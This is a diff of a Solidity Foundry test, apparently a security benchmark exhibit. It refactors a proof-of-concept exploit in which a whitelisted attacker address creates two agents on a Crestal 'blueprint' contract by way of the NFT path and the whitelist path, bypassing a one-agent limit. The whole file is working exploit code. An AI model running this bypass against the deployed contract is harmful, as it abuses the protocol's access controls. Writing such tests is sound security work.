@@ -5,56 +5,52 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L04_r1 is ExhibitHarness {
-    function exploit() internal override {
-        _impact("token_decimals", 18);
+    MockERC721 internal nft;
+    address internal attacker = address(0xBEEF);
+    bytes32 internal constant P1 = bytes32(uint256(1));
+    bytes32 internal constant P2 = bytes32(uint256(2));
+    string internal constant PROPOSAL = "proposal";
+    string internal constant URL = "https://app.crestal.network";
 
-        address attacker = address(0xBEEF);
-        _attacker(attacker);
-
-        MockERC721 nft = new MockERC721();
+    function _setup() private {
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-
+        blueprint.addWhitelistAddress(attacker);
         nft.mint(attacker, 1);
         nft.mint(attacker, 2);
-
-        blueprint.addWhitelistAddress(attacker);
-
-        bytes32 p1 = keccak256("project-one");
-        bytes32 p2 = keccak256("project-two");
-
-        _firstAgentViaNFT(attacker, p1, 1);
-        _secondAgentViaWhitelist(attacker, p2, 2);
     }
 
-    function _firstAgentViaNFT(address attacker, bytes32 projectId, uint256 tokenId) private {
-        vm.prank(attacker);
-        bytes32 requestID = blueprint.createAgentWithNFT(
-            projectId,
-            "proposal-one",
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _setup();
+
+        bytes memory data1 = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            P1,
+            PROPOSAL,
             address(0),
-            "server",
-            tokenId
+            URL,
+            uint256(1)
         );
+        vm.prank(attacker);
+        bool ok1 = _bypass("whitelistedCreatesAgentViaNFT", address(blueprint), data1);
+        assertTrue(ok1, "createAgentWithNFT failed");
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 1, "whitelist status changed");
 
-        assertTrue(requestID != bytes32(0), "first agent creation failed");
-        assertEq(uint8(blueprint.whitelistUsers(attacker)), 1, "whitelist status changed by NFT path");
-    }
-
-    function _secondAgentViaWhitelist(address attacker, bytes32 projectId, uint256 tokenId) private {
-        bytes memory data = abi.encodeWithSignature(
+        bytes memory data2 = abi.encodeWithSignature(
             "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
-            projectId,
-            "proposal-two",
+            P2,
+            PROPOSAL,
             address(0),
-            "server",
-            tokenId
+            URL,
+            uint256(2)
         );
-
         vm.prank(attacker);
-        bool ok = _bypass("whitelistedUserCreatesSecondAgentViaWhitelist", address(blueprint), data);
-        assertTrue(ok, "bypass failed");
-
-        assertEq(uint8(blueprint.whitelistUsers(attacker)), 2, "whitelist status not pickup");
-        assertEq(blueprint.getLatestUserProjectID(attacker), projectId, "second project not latest");
+        bool ok2 = _bypass("whitelistedCreatesSecondAgent", address(blueprint), data2);
+        assertTrue(ok2, "second agent creation failed");
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 2, "whitelist status not pickup");
+        assertEq(blueprint.getLatestUserProjectID(attacker), P2, "second project not set");
     }
 }
